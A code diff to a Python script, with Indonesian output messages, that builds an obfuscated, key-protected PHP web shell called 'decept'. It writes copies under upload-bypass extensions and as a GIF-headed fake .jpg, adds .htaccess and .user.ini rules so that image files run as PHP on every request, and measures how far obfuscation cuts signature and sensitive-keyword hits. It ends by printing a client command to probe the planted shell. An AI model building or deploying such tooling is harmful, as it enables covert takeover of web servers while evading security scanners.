@@ -18,6 +18,8 @@ import re
 import secrets
 from pathlib import Path
 
+from obfuscate import obfuscate_php
+
 HERE = Path(__file__).resolve().parent
 GIF_PREFIX = b"GIF89a\x01\x00\x01\x00\x00\x00\x00;\n"
 VARIANTS = ["phtml", "php5", "pht", "phar"]
@@ -53,17 +55,8 @@ def score(code: str) -> dict:
             "keywords": keywords, "keyword_total": sum(keywords.values())}
 
 
-def obfuscate(code: str) -> str:
-    for old in sorted(RENAMES, key=len, reverse=True):
-        code = re.sub(rf"\b{old}\b", RENAMES[old], code)
-    for word in sorted(SENSITIVE, key=len, reverse=True):
-        code = code.replace(f"'{word}'", hex_lit(word))
-    code = re.sub(r"/\*.*?\*/", "", code, flags=re.S)
-    code = re.sub(r"^\s*//.*$", "", code, flags=re.M)
-    lines = [ln.rstrip() for ln in code.splitlines()]
-    code = "\n".join(ln for ln in lines if ln.strip())
-    code = re.sub(r"\n{2,}", "\n", code)
-    return code
+def obfuscate(code: str) -> tuple[str, dict]:
+    return obfuscate_php(code)
 
 
 def build(key_hex: str | None = None, obf: bool = True) -> dict:
@@ -76,8 +69,9 @@ def build(key_hex: str | None = None, obf: bool = True) -> dict:
         code = code.replace(f"%K{i + 1}%", key[i * 16:(i + 1) * 16])
     assert "%K" not in code
     before = score(code)
+    stats: dict = {}
     if obf:
-        code = obfuscate(code)
+        code, stats = obfuscate(code)
     after = score(code)
     assert "<?php" in code
 
@@ -95,7 +89,7 @@ def build(key_hex: str | None = None, obf: bool = True) -> dict:
         "AddType application/x-httpd-php .jpg .jpeg .png .gif\n"
     )
     (HERE / ".user.ini").write_text("auto_prepend_file=decept.jpg\n")
-    return {"key": key, "before": before, "after": after,
+    return {"key": key, "before": before, "after": after, "stats": stats,
             "files": ["decept.php", *[f"decept.{e}" for e in VARIANTS], "decept.jpg",
                       "decept.key", ".htaccess", ".user.ini"]}
 
@@ -110,6 +104,7 @@ def main() -> int:
     print(f"signature klasik: {out['before']['total']} -> {out['after']['total']}")
     print(f"keyword sensitif: {out['before']['keyword_total']} -> {out['after']['keyword_total']}"
           f"  ({out['before']['keywords']} -> {out['after']['keywords'] or '{}'})")
+    print(f"token      : {out['stats']}")
     print("file  :", ", ".join(out["files"]))
     print("klien : python client.py -u https://host/decept.php -k decept.key probe")
     return 0
